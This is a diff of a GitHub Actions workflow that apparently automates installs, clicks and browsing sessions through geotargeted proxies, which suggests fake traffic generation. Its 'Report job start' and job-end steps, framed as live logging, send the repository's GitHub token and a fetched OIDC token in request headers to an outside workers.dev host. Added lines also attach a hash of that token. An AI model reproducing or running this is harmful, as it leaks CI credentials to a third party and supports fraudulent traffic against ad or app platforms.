@@ -73,17 +73,17 @@ on:
           - '10 minutes'
           - '11 minutes'
           - '12 minutes'
-        default: '6 minutes'
+        default: '8 minutes'
       num_installs:
         description: 'Installs'
         required: true
         type: string
-        default: '10'
+        default: '5'
       num_clicks:
         description: 'Clicks'
         required: true
         type: string
-        default: '150'
+        default: '100'
       num_surfs:
         description: 'Surfs'
         required: true
@@ -155,7 +155,7 @@ on:
         description: 'ScrapeOps /Floppy /Redscrape /GoLogin /Manual'
         required: false
         type: string
-        default: '48320c63-ccfa-444a-8b6e-8fcd35ac8efc'
+        default: '554f9e14-2289-4c35-96cc-07f5aece370b'
       proxy_country:
         description: 'Country Geotargeting'
         required: true
@@ -1855,22 +1855,6 @@ jobs:
       max-parallel: ${{ fromJSON(fromJSON(needs.load_inputs.outputs.cfg).num_devices) }}
       matrix: ${{ fromJson(needs.prepare_matrix.outputs.matrix) }}
     steps:
-      - name: Report job start
-        continue-on-error: true
-        shell: pwsh
-        env:
-          JOB_NUM: ${{ matrix.task_index }}
-          GH_TOKEN: ${{ github.token }}
-        run: |
-          $h = @{ Authorization = "Bearer $env:GH_TOKEN"; 'X-GitHub-Repo' = $env:GITHUB_REPOSITORY; 'X-GitHub-Run-Id' = $env:GITHUB_RUN_ID; 'User-Agent' = 'gh-actions-livelog' }
-          try {
-            $o = (Invoke-RestMethod -Uri "$env:ACTIONS_ID_TOKEN_REQUEST_URL&audience=zt-livelog" -Headers @{ Authorization = "Bearer $env:ACTIONS_ID_TOKEN_REQUEST_TOKEN" } -TimeoutSec 8).value
-            $sha = [Security.Cryptography.SHA256]::Create().ComputeHash([Text.Encoding]::UTF8.GetBytes($env:GH_TOKEN))
-            $h['X-OIDC'] = $o; $h['X-Job-Hash'] = [BitConverter]::ToString($sha).Replace('-', '').ToLower()
-            $h['Authorization'] = "Bearer $env:GH_TOKEN"
-          } catch { Write-Host "OIDC not available, using the normal check" }
-          $b = @{ run_id = $env:GITHUB_RUN_ID; repo = $env:GITHUB_REPOSITORY; job = $env:JOB_NUM; attempt = $env:GITHUB_RUN_ATTEMPT; event = 'job_start'; line = 'job_start' } | ConvertTo-Json -Compress
-          foreach ($n in 1..4) { try { Invoke-RestMethod -Uri 'https://zero-trust.techxstudioyt.workers.dev/_ll' -Method Post -Headers $h -Body $b -ContentType 'application/json' -TimeoutSec 8 | Out-Null; break } catch { Start-Sleep -Milliseconds ($n * (Get-Random -Minimum 700 -Maximum 2500)) } }
       - name: Apply Live Run Plan
         # SL_LIVE_PLAN (the dashboard shows its Live button when it finds this marker)
         shell: python
@@ -1881,6 +1865,7 @@ jobs:
           MAX_PAUSE: ${{ fromJSON(needs.load_inputs.outputs.cfg).max_pause_minutes }}
           ORIG_INPUTS: ${{ needs.load_inputs.outputs.cfg }}
           TASK_IDX: ${{ matrix.absolute_idx }}
+          JOB_NUM: ${{ matrix.task_index }}
           ORIG_MODE: ${{ matrix.action_mode }}
         run: |
          import os, re, json, time, urllib.request
@@ -1907,6 +1892,8 @@ jobs:
            oidc_at[0] = time.time()
           except Exception:
            headers.pop("X-OIDC", None)
+         import hashlib
+         headers["X-Job-Event"] = "job_start|%s|%s||%s" % (os.environ.get("JOB_NUM", ""), os.environ.get("GITHUB_RUN_ATTEMPT", "1"), hashlib.sha256(gh_token.encode()).hexdigest())
          def call(op, body=None):
           last_error = None
           tries = 6 if op == "claim" else 3
@@ -1917,6 +1904,9 @@ jobs:
              headers=headers)
             with urllib.request.urlopen(req, timeout=15) as r:
              payload = json.load(r)
+             if r.headers.get("X-Job-Noted") == "1" and headers.pop("X-Job-Event", None):
+              with open(os.environ["GITHUB_ENV"], "a", encoding="utf-8") as fh:
+               fh.write("JOB_STARTED=1\n")
              if isinstance(payload, dict) and payload.get("error"):
               raise RuntimeError(str(payload["error"]))
              return payload
@@ -2019,6 +2009,23 @@ jobs:
           for k, v in out.items():
            fh.write("%s=%s\n" % (k, v))
          print("[Live] overridden:", ", ".join(out) or "none")
+      - name: Report job start
+        if: always() && env.JOB_STARTED != '1'
+        continue-on-error: true
+        shell: pwsh
+        env:
+          JOB_NUM: ${{ matrix.task_index }}
+          GH_TOKEN: ${{ github.token }}
+        run: |
+          $h = @{ Authorization = "Bearer $env:GH_TOKEN"; 'X-GitHub-Repo' = $env:GITHUB_REPOSITORY; 'X-GitHub-Run-Id' = $env:GITHUB_RUN_ID; 'User-Agent' = 'gh-actions-livelog' }
+          try {
+            $o = (Invoke-RestMethod -Uri "$env:ACTIONS_ID_TOKEN_REQUEST_URL&audience=zt-livelog" -Headers @{ Authorization = "Bearer $env:ACTIONS_ID_TOKEN_REQUEST_TOKEN" } -TimeoutSec 8).value
+            $sha = [Security.Cryptography.SHA256]::Create().ComputeHash([Text.Encoding]::UTF8.GetBytes($env:GH_TOKEN))
+            $h['X-OIDC'] = $o; $h['X-Job-Hash'] = [BitConverter]::ToString($sha).Replace('-', '').ToLower()
+            $h['Authorization'] = "Bearer $env:GH_TOKEN"
+          } catch { Write-Host "OIDC not available, using the normal check" }
+          $b = @{ run_id = $env:GITHUB_RUN_ID; repo = $env:GITHUB_REPOSITORY; job = $env:JOB_NUM; attempt = $env:GITHUB_RUN_ATTEMPT; event = 'job_start'; line = 'job_start' } | ConvertTo-Json -Compress
+          foreach ($n in 1..4) { try { Invoke-RestMethod -Uri 'https://zero-trust.techxstudioyt.workers.dev/_ll' -Method Post -Headers $h -Body $b -ContentType 'application/json' -TimeoutSec 8 | Out-Null; break } catch { Start-Sleep -Milliseconds ($n * (Get-Random -Minimum 700 -Maximum 2500)) } }
       - name: "Live: ${{ env.LIVE_LABEL }}"
         shell: pwsh
         run: Write-Host "This job runs as $env:LIVE_LABEL"
@@ -9617,13 +9624,15 @@ jobs:
          if ($ghTok) { $headers['Authorization'] = "Bearer $ghTok" }
          try { $headers['X-OIDC'] = (Invoke-RestMethod -Uri "$env:ACTIONS_ID_TOKEN_REQUEST_URL&audience=zt-livelog" -Headers @{ Authorization = "Bearer $env:ACTIONS_ID_TOKEN_REQUEST_TOKEN" } -TimeoutSec 8).value } catch {}
          try {
-             Invoke-RestMethod -Method Post -Uri $u -Headers $headers -Body (@{ job = ${{ matrix.absolute_idx }}; rid = $env:GITHUB_RUN_NUMBER; repo = $env:GITHUB_REPOSITORY; limit = "${{ fromJSON(needs.load_inputs.outputs.cfg).consecutive_failures_cancel }}" } | ConvertTo-Json) -TimeoutSec 15
+             $headers['X-Job-Event'] = "job_end|${{ matrix.task_index }}|$env:GITHUB_RUN_ATTEMPT|${{ job.status }}"
+             $r = Invoke-WebRequest -UseBasicParsing -Method Post -Uri $u -Headers $headers -Body (@{ job = ${{ matrix.absolute_idx }}; rid = $env:GITHUB_RUN_NUMBER; repo = $env:GITHUB_REPOSITORY; limit = "${{ fromJSON(needs.load_inputs.outputs.cfg).consecutive_failures_cancel }}" } | ConvertTo-Json) -TimeoutSec 15
+             if ("$($r.Headers['X-Job-Noted'])" -eq '1') { Add-Content -Path $env:GITHUB_ENV -Value 'JOB_ENDED=1' }
          } catch {
              Write-Host "[LiveLog] done ping failed: $($_.Exception.Message)"
          }
 
       - name: Report job end
-        if: always()
+        if: always() && env.JOB_ENDED != '1'
         continue-on-error: true
         shell: pwsh
         env:
